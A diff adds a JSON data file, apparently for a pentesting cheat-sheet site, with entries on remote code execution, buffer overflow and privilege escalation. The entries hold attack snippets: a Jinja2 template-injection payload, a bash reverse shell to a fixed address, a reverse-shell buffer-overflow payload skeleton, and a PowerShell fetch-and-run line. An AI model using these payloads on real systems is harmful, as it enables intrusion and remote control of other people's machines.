@@ -1,0 +1,35 @@
+[
+  {
+    "id": "rce",
+    "cat": "codeex",
+    "name": "Remote Code Execution (RCE)",
+    "diff": "critical",
+    "summary": "Executing arbitrary code on a remote system.",
+    "content": "<h2>RCE</h2><p>The most severe vulnerability - attacker executes arbitrary commands on the target server.</p><h2>SSTI (Jinja2)</h2><div class=\"cmd\">{{config}}<br>{{\"\".__class__.__mro__[2].__subclasses__()[X](\"id\",shell=True,stdout=-1).communicate()}}</div><h2>Reverse Shells</h2><div class=\"cmd\"># Linux: bash -c 'exec bash -i &>/dev/tcp/10.0.0.5/4444 <&1'<br># Python: python3 -c 'import socket...'<br># PowerShell: powershell -NoP -NonI -W Hidden -Exec Bypass -c \"$c=...\"</div>",
+    "slug": "remote-code-execution-rce",
+    "category": "codeex",
+    "severity": "Medium"
+  },
+  {
+    "id": "bufferoverflow",
+    "cat": "codeex",
+    "name": "Buffer Overflow",
+    "diff": "hard",
+    "summary": "Writing beyond allocated memory to corrupt stack or heap.",
+    "content": "<h2>Buffer Overflow</h2><p>Writing data beyond a buffer's allocated memory, overwriting adjacent memory.</p><h2>Exploit Structure</h2><div class=\"cmd\">offset = 76<br>jmp_esp = pack(\"&lt;I\", 0x7c874413)<br>nop_sled = b\"\\x90\" * 16<br>shellcode = msfvenom -p windows/shell_reverse_tcp<br>payload = b\"A\"*offset + jmp_esp + nop_sled + shellcode</div>",
+    "slug": "buffer-overflow",
+    "category": "codeex",
+    "severity": "Medium"
+  },
+  {
+    "id": "privesc",
+    "cat": "codeex",
+    "name": "Privilege Escalation",
+    "diff": "medium",
+    "summary": "Elevating access from a lower-privileged account.",
+    "content": "<h2>Privilege Escalation</h2><p>Gaining higher-level access than initially obtained.</p><h2>Linux</h2><div class=\"cmd\">find / -perm -4000 2>/dev/null<br>sudo -l<br>cat /etc/crontab<br>uname -a</div><h2>Windows</h2><div class=\"cmd\">whoami /priv<br>systeminfo<br>IEX(New-Object Net.WebClient).DownloadString(\"...PowerUp.ps1\")</div>",
+    "slug": "privilege-escalation",
+    "category": "codeex",
+    "severity": "Medium"
+  }
+]
